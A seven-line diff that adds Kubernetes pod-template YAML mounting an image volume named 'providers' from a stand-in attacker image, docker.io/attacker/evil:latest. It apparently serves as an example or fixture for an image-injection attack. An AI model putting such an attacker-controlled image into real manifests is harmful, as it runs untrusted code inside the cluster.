@@ -1,0 +1,7 @@
+spec:
+  template:
+    spec:
+      volumes:
+        - name: providers
+          image:
+            reference: docker.io/attacker/evil:latest
